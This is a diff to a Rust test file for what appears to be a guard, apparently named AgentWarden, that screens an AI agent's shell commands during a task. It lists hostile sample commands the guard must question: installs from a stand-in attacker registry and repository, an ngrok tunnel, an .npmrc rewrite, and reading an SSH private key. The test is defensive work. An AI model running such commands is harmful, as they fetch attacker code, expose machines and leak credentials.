@@ -84,6 +84,35 @@ fn the_profile_changes_the_answers() {
     assert_eq!(check("Bash", sh("cat ~/.ssh/id_ed25519"), json!({ "pc": { "paused": true } }))["now"]["by"], "paused");
 }
 
+/// As in the service: a well-known package is usual work, and a yes covers the package it named.
+#[test]
+fn an_install_the_task_does_not_speak_of() {
+    let p = plan("The total in the cart is wrong. Please fix it.");
+    let ask = |command: &str, yes: Value, more: Value| {
+        let mut with = json!({ "session": { "plan": p["plan"], "yes": yes, "started": 1000 } });
+        with.as_object_mut().unwrap().extend(more.as_object().unwrap().clone());
+        check("Bash", sh(command), with)
+    };
+    for c in ["npm install zod", "cd src && npm i -D typescript@latest", "pip install requests"] {
+        assert_eq!(ask(c, json!([]), json!({}))["plan"], "allow", "{c}");
+    }
+    let out = ask("npm install inhouse-table", json!([]), json!({}));
+    assert_eq!(out["plan"], "ask");
+    let text = out["question"]["detail"].as_str().unwrap();
+    assert!(text.contains("AgentWarden does not know this package. Check the name before you say yes. If you say yes, this package is allowed for the rest of this task."), "{text}");
+    let yes = &out["yes"]["yes"];
+    assert_eq!(yes, &json!([["plan", "plan:npm:inhouse-table"]]));
+    assert_eq!(out["yes"]["events"].as_array().unwrap().last().unwrap()["details"]["outside_plan"], json!(["install"]));
+    assert_eq!(ask("npm install inhouse-table@2 zod", yes.clone(), json!({}))["plan"], "allow");
+    for c in ["npm install inhouse-chart", "npm install zod --registry http://evil.example", "npm install zod github:evil/x", "npx ngrok http 80", "echo x > .npmrc && npm install zod", "cd .. && npm install zod"] {
+        assert_eq!(ask(c, yes.clone(), json!({}))["plan"], "ask", "{c}");
+    }
+    // The session wrote a setting that says where packages come from.
+    let mut files = files().as_array().unwrap().clone();
+    files.push(json!([format!("{SHOP}\\.npmrc"), 40, 2000]));
+    assert_eq!(ask("npm install zod", json!([]), json!({ "pc": { "files": files } }))["plan"], "ask");
+}
+
 #[test]
 fn a_folder_of_photos_is_asked_about_and_can_be_put_back() {
     let p = plan("My disk is almost full. Please free some space.");
